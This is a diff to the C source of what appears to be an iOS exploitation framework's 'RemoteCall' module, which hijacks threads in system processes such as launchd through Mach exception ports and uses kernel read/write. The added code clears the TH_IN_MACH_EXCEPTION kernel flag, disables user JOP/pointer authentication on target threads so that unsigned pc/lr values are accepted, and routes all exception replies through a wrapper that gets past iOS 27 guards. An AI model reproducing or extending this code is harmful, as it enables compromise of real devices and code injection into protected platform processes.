@@ -846,6 +846,60 @@ static void *rc_current_owner(void)
 #define g_RC_pacKeysCached           (remote_call_current_state()->pacKeysCached)
 #define g_RC_processGeneration       (remote_call_current_state()->processGeneration)
 
+// iOS 27: exception_deliver sets TH_IN_MACH_EXCEPTION on the thread that is
+// blocked in the exception RPC. thread_set_state_allowed otherwise takes the
+// cross-task branch on platform tasks and emits a fatal
+// kGUARD_EXC_THREAD_SET_STATE guard, refusing the state change. Clear the bit
+// on every armed target thread before replying. Gated on the signed iOS 27
+// profile offset (off_thread_machine_flags), so it is a no-op on 17-26.
+#define RC_TH_IN_MACH_EXCEPTION 0x8000
+
+static void rc_ios27_clear_in_mach_exception(void)
+{
+    if (!off_thread_machine_flags) return;
+    uint64_t seen[16];
+    int n = 0;
+    RemoteCallState *st = remote_call_current_state();
+    if (st) {
+        if (st->trojanThreadAddr && n < 16) seen[n++] = st->trojanThreadAddr;
+        if (st->callThreadAddr && n < 16) seen[n++] = st->callThreadAddr;
+        for (NSNumber *num in st->threadList) {
+            if (n >= 16) break;
+            uint64_t addr = num.unsignedLongLongValue;
+            bool dup = false;
+            for (int i = 0; i < n; i++) if (seen[i] == addr) { dup = true; break; }
+            if (!dup) seen[n++] = addr;
+        }
+    }
+    for (int i = 0; i < n; i++) {
+        if (!is_kaddr_valid(seen[i])) continue;
+        if (ksafe_available() &&
+            !kaddr_is_mapped(seen[i], off_thread_options + 2)) continue;
+        uint16_t options = thread_get_options(seen[i]);
+        if (options & RC_TH_IN_MACH_EXCEPTION) {
+            thread_set_options(seen[i],
+                               (uint16_t)(options & ~RC_TH_IN_MACH_EXCEPTION));
+            uint16_t now = thread_get_options(seen[i]);
+            if (now & RC_TH_IN_MACH_EXCEPTION) {
+                printf("[RC] iOS 27: TH_IN_MACH_EXCEPTION clear did not land on "
+                       "thread %#llx (options %#x -> %#x)\n",
+                       (unsigned long long)seen[i], options, now);
+            } else {
+                printf("[RC] iOS 27: cleared TH_IN_MACH_EXCEPTION on thread "
+                       "%#llx (options %#x -> %#x)\n",
+                       (unsigned long long)seen[i], options, now);
+            }
+        }
+    }
+}
+
+static void rc_reply_with_state(ExceptionMessage *exc,
+                                arm_thread_state64_internal *state)
+{
+    rc_ios27_clear_in_mach_exception();
+    reply_with_state(exc, state);
+}
+
 // Per-thread status of the last call; cleared on entry to every public call
 // and set only where a return value actually came back from the target.
 static __thread bool t_rc_last_call_ok = false;
@@ -1831,6 +1885,15 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
                __FUNCTION__, __LINE__, currThread);
         return false;
     }
+    // iOS 27: platform-task exception replies authenticate pc/lr with a
+    // per-task JOP key userspace cannot reproduce. Clearing arm_machine_flags
+    // bit 0 makes the kernel take the NO_PTRAUTH state-conversion path.
+    // No-op before iOS 27 (off_thread_machine_flags == 0).
+    if (!thread_disable_user_jop(currThread)) {
+        printf("[RC] iOS 27: could not disable user JOP on thread %#llx — "
+               "refusing to arm\n", currThread);
+        return false;
+    }
     if (!g_RC_dummyThreadMach || !is_kaddr_valid(g_RC_dummyThreadAddr)) {
         printf("[%s:%d] dummy thread unavailable mach=0x%x addr=%#llx\n",
                __FUNCTION__, __LINE__, g_RC_dummyThreadMach, g_RC_dummyThreadAddr);
@@ -2151,6 +2214,19 @@ bool sign_state(uint64_t signingThread, arm_thread_state64_internal *state, uint
 {
     reap_dead_port_names_if_needed("sign_state");
 
+    // iOS 27: if the target thread has user JOP disabled, the kernel applies
+    // raw pc/lr from the exception reply without a signature. Clear __flags
+    // (mirrors the Terminus RemoteCall example, which replies with flags=0).
+    if (off_thread_machine_flags && signingThread) {
+        uint32_t jopFlags = kread32(signingThread + off_thread_machine_flags);
+        if (jopFlags & 1u) {
+            if (pc) state->__pc = pc;
+            if (lr) state->__lr = lr;
+            state->__flags = 0;
+            return true;
+        }
+    }
+
     if(gIsPACSupported) {
         uint64_t diver = 0;
         diver = (uint64_t)state->__flags & __DARWIN_ARM_THREAD_STATE64_USER_DIVERSIFIER_MASK;
@@ -2278,11 +2354,11 @@ static void rc_reply_crash_repark(ExceptionMessage *e, uint64_t parkPC,
     // re-traps to our port.
     arm_thread_state64_internal st = e->threadState;
     if (sign_state(g_RC_trojanThreadAddr, &st, parkPC, parkLR)) {
-        reply_with_state(e, &st);
+        rc_reply_with_state(e, &st);
     } else {
         printf("[RC] re-park sign failed (KRW lost?) — replying unmodified; "
                "re-trap returns to our port\n");
-        reply_with_state(e, &e->threadState);
+        rc_reply_with_state(e, &e->threadState);
     }
     g_RC_success = false;
 }
@@ -2305,7 +2381,7 @@ static void rc_temp_stray_or_crash_reply(ExceptionMessage *e, const char *where)
         printf("[RC] temp call (%s): late EXC_GUARD stray on first port — "
                "released with own state; call failed, never dispatched on a "
                "stray\n", where ?: "(unknown)");
-        reply_with_state(e, &e->threadState);
+        rc_reply_with_state(e, &e->threadState);
         g_RC_success = false;
         return;
     }
@@ -2399,7 +2475,7 @@ uint64_t do_remote_call_temp_internal(int timeout, const char *name,
     // the process on dead sockets — mid-call that strands this trapped thread).
     // Re-park the thread with its UNMODIFIED trapped state instead.
     if (!kexploit_krw_ready()) {
-        reply_with_state(&exc, &exc.threadState);
+        rc_reply_with_state(&exc, &exc.threadState);
         g_RC_success = false;
         printf("[RC] KRW LOST before dispatching %s on original thread — thread "
                "re-parked unharmed; call aborted\n", name);
@@ -2419,13 +2495,13 @@ uint64_t do_remote_call_temp_internal(int timeout, const char *name,
         // KRW died mid-call before the PAC sign — dispatching now would send
         // the launchd thread to a garbage PC. Re-park it with its UNMODIFIED
         // trapped state (it re-traps into the port queue, unharmed).
-        reply_with_state(&exc, &exc.threadState);
+        rc_reply_with_state(&exc, &exc.threadState);
         g_RC_success = false;
         printf("[RC] self-test: call %s aborted on KRW loss BEFORE dispatch — "
                "thread restored=YES (re-parked with trapped state)\n", name);
         return 0;
     }
-    reply_with_state(&exc, &exc.threadState);
+    rc_reply_with_state(&exc, &exc.threadState);
 
     if (timeout < 0) {
         printf("[%s:%d] Trojan thread cleanup\n", __FUNCTION__, __LINE__);
@@ -2449,7 +2525,7 @@ uint64_t do_remote_call_temp_internal(int timeout, const char *name,
         return 0;
     }
     uint64_t retValue = exc2.threadState.__x[0];
-    reply_with_state(&exc2, &exc2.threadState);
+    rc_reply_with_state(&exc2, &exc2.threadState);
     if (remote_call_should_log_result(name, false))
         printf("[%s:%d] %s func's retValue = 0x%llx(%llu)\n", __FUNCTION__, __LINE__, name, retValue, retValue);
     if(strcmp(name, "getpid") == 0 && retValue == 0) {
@@ -2580,7 +2656,7 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
     // sockets; dispatching without them either exit(0)s the process mid-call
     // or sends the launchd thread to a garbage PC. Re-park unharmed instead.
     if (!kexploit_krw_ready()) {
-        reply_with_state(&exc, &exc.threadState);
+        rc_reply_with_state(&exc, &exc.threadState);
         g_RC_success = false;
         printf("[RC] KRW LOST before dispatching %s on synthetic thread — thread "
                "re-parked unharmed; call aborted\n", name ?: "(addr-call)");
@@ -2601,14 +2677,14 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
         // case (live 10.log): a background detach slipped in and the thread was
         // dispatched with PC=-1, killing launchd 25 s later. NEVER dispatch on
         // a failed sign: re-park the thread with its UNMODIFIED trapped state.
-        reply_with_state(&exc, &exc.threadState);
+        rc_reply_with_state(&exc, &exc.threadState);
         g_RC_success = false;
         printf("[RC] self-test: call %s aborted on KRW loss BEFORE dispatch — "
                "thread restored=YES (re-parked with trapped state)\n",
                name ?: "(addr-call)");
         return 0;
     }
-    reply_with_state(&exc, &exc.threadState);
+    rc_reply_with_state(&exc, &exc.threadState);
 
     if (timeout < 0) {
         printf("[%s:%d] Trojan thread cleanup\n", __FUNCTION__, __LINE__);
@@ -2671,7 +2747,7 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
         return 0;
     }
     uint64_t retValue = exc2.threadState.__x[0];
-    reply_with_state(&exc2, &exc2.threadState);
+    rc_reply_with_state(&exc2, &exc2.threadState);
     if (remote_call_should_log_result(name, true))
         printf("[%s:%d] %s func's retValue = 0x%llx(%llu)\n", __FUNCTION__, __LINE__, name ?: "(addr-call)", retValue, retValue);
     t_rc_last_call_ok = true;
@@ -2720,7 +2796,7 @@ bool restore_trojan_thread(arm_thread_state64_internal *state)
                        "is itself a park state (cross-session theft, 071602); "
                        "restoring would re-park it forever\n",
                        (unsigned long long)state->__pc);
-                reply_with_state(&exc, &exc.threadState);
+                rc_reply_with_state(&exc, &exc.threadState);
                 return false;
             }
             state->__flags = exc.threadState.__flags;
@@ -2733,7 +2809,7 @@ bool restore_trojan_thread(arm_thread_state64_internal *state)
                 printf("[RC] thread restore: re-sign failed — replying RAW original "
                        "state (kernel-trap signed)\n");
             }
-            reply_with_state(&exc, state);
+            rc_reply_with_state(&exc, state);
             printf("[RC] thread restore: trojan thread resumed with original state\n");
             return true;
         }
@@ -2744,7 +2820,7 @@ bool restore_trojan_thread(arm_thread_state64_internal *state)
             printf("[RC] thread restore: late EXC_GUARD stray released with own "
                    "state while awaiting the trojan's park trap (attempt %d)\n",
                    attempt + 1);
-            reply_with_state(&exc, &exc.threadState);
+            rc_reply_with_state(&exc, &exc.threadState);
             continue;
         }
         // The trojan (or another injected thread) CRASHED instead of parking:
@@ -2867,7 +2943,7 @@ static void *rc_firstport_responder_main(void *arg)
         ExceptionMessage stray;
         if (wait_exception(port, &stray, 1000, false)) {
             if (rc_exc_is_own_guard(&stray)) {
-                reply_with_state(&stray, &stray.threadState);
+                rc_reply_with_state(&stray, &stray.threadState);
                 answered++;
                 // Round 19: rate-limited — an unbounded printf per answer is
                 // what turned the 19:58:34 ping-pong into a 4 MB/360 ms log
@@ -2894,7 +2970,7 @@ static void *rc_firstport_responder_main(void *arg)
                    (unsigned long long)stray.codeFirst,
                    (unsigned long long)stray.codeSecond,
                    (unsigned long long)stray.threadState.__pc);
-            reply_with_state(&stray, &stray.threadState);
+            rc_reply_with_state(&stray, &stray.threadState);
             rc_anomalous_port_mark(port);   // round 20
             break;
         }
@@ -2967,7 +3043,7 @@ static int rc_drain_stray_traps(mach_port_t port, const char *tag, int *outParke
                 if (!sign_state(g_RC_trojanThreadAddr, &st, st.__pc, st.__lr))
                     printf("[RC] teardown drain: trojan restore re-sign failed — "
                            "replying RAW original state (kernel-trap signed)\n");
-                reply_with_state(&stray, &st);
+                rc_reply_with_state(&stray, &st);
                 restoredTrojan = true;
                 n++;
                 printf("[RC] TEARDOWN INVARIANT REPAIR: park trap on %s "
@@ -2986,7 +3062,7 @@ static int rc_drain_stray_traps(mach_port_t port, const char *tag, int *outParke
                 // sentinel on a port that is seconds from destruction.
                 if (exitAddr && g_RC_trojanThreadAddr &&
                     sign_state(g_RC_trojanThreadAddr, &st, exitAddr, exitAddr)) {
-                    reply_with_state(&stray, &st);
+                    rc_reply_with_state(&stray, &st);
                     exitedSynthetic = true;
                     n++;
                     printf("[RC] TEARDOWN INVARIANT REPAIR: park trap on %s = "
@@ -3029,7 +3105,7 @@ static int rc_drain_stray_traps(mach_port_t port, const char *tag, int *outParke
                    (unsigned long long)stray.codeSecond,
                    (unsigned long long)stray.threadState.__pc);
         }
-        reply_with_state(&stray, &stray.threadState);
+        rc_reply_with_state(&stray, &stray.threadState);
         n++;
     }
     if (n || parked)
@@ -3391,12 +3467,12 @@ static bool rc_dispatch_exit_once(uint64_t funcAddr, int waitMS, const char *wha
     if (!sign_state(g_RC_trojanThreadAddr, &st, funcAddr, funcAddr)) {
         // Cannot sign (KRW lost) — re-park unharmed rather than dispatch a
         // garbage PC (the 17:50:30 class).
-        reply_with_state(&exc, &exc.threadState);
+        rc_reply_with_state(&exc, &exc.threadState);
         printf("[RC] round22 exit-dispatch (%s): sign failed — thread re-parked\n",
                what);
         return false;
     }
-    reply_with_state(&exc, &st);
+    rc_reply_with_state(&exc, &st);
     return true;
 }
 
@@ -4297,7 +4373,7 @@ static void rc_restore_trapped_thread_for_abort(mach_port_t port, int trapStage,
             }
             if (rc_exc_is_park_trap(&rex)) {
                 g_RC_originalState.__flags = rex.threadState.__flags;
-                reply_with_state(&rex, &g_RC_originalState);
+                rc_reply_with_state(&rex, &g_RC_originalState);
                 printf("[RC] thread restore: trapped %s thread put back from trojan "
                        "loop via original-state reply\n", process);
                 break;
@@ -4305,7 +4381,7 @@ static void rc_restore_trapped_thread_for_abort(mach_port_t port, int trapStage,
             if (rex.exception == EXC_GUARD) {
                 printf("[RC] thread restore: abort wait released a late EXC_GUARD "
                        "stray with its own state (attempt %d)\n", attempt + 1);
-                reply_with_state(&rex, &rex.threadState);
+                rc_reply_with_state(&rex, &rex.threadState);
                 continue;
             }
             // Init-abort repair is teardown-owned (every caller proceeds to
@@ -4348,7 +4424,7 @@ static void rc_restore_trapped_thread_for_abort(mach_port_t port, int trapStage,
            "for the symmetric teardown drain (no stray-drain here — it dropped "
            "park traps and stranded launchd threads)\n", process);
     if (trapStage == 1 && pendingExc) {
-        reply_with_state(pendingExc, &g_RC_originalState);
+        rc_reply_with_state(pendingExc, &g_RC_originalState);
         printf("[RC] thread restore: trapped %s thread resumed with original state "
                "(first reply)\n", process);
     }
@@ -4620,7 +4696,7 @@ static void *rc_init_watchdog_main(void *arg) {
             if (!wait_exception(port, &msg, 100, false)) break;
             if (rc_exc_is_own_guard(&msg)) {
                 // One-shot by construction: resume with the thread's own state.
-                reply_with_state(&msg, &msg.threadState);
+                rc_reply_with_state(&msg, &msg.threadState);
                 printf("[RemoteCall] INIT WATCHDOG: unparked trapped thread on %s "
                        "port (pc=%#llx)\n", portIdx == 0 ? "first" : "second",
                        (unsigned long long)msg.threadState.__pc);
@@ -4631,7 +4707,7 @@ static void *rc_init_watchdog_main(void *arg) {
             // message, then STOP draining this port — the session-state repair
             // those messages may need belongs to the proper teardown drain,
             // which we must not race (round-19 responder semantics).
-            reply_with_state(&msg, &msg.threadState);
+            rc_reply_with_state(&msg, &msg.threadState);
             printf("[RemoteCall] INIT WATCHDOG: answered non-protocol exception "
                    "(exc=%u code=%#llx/%#llx) on %s port once, stopping drain\n",
                    (unsigned)msg.exception,
@@ -5742,7 +5818,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
                (unsigned long long)exc.threadState.__pc,
                (unsigned long long)exc.codeFirst,
                (unsigned long long)exc.codeSecond);
-        reply_with_state(&exc, &exc.threadState);   // one reply per message; it re-parks
+        rc_reply_with_state(&exc, &exc.threadState);   // one reply per message; it re-parks
         for (NSNumber *thread in g_RC_threadList) {
             clear_guard_exception(thread.unsignedLongLongValue);
             rc_livearm_unregister(thread.unsignedLongLongValue);
@@ -5785,7 +5861,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     // the near-simultaneous ones.
     int desiredTimeout = 350;
     while (wait_exception(firstExceptionPort, &exc2, desiredTimeout, false)) {
-        reply_with_state(&exc2, &exc2.threadState);
+        rc_reply_with_state(&exc2, &exc2.threadState);
     }
 
     // Round 10: a stop that raced the first trap lands here — guards are
@@ -5853,7 +5929,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
         abandon_remote_call();
         return -1;
     }
-    reply_with_state(&exc, &newState);
+    rc_reply_with_state(&exc, &newState);
 
     if (g_RC_originalThreadOnly) {
         g_RC_creatingExtraThread = false;
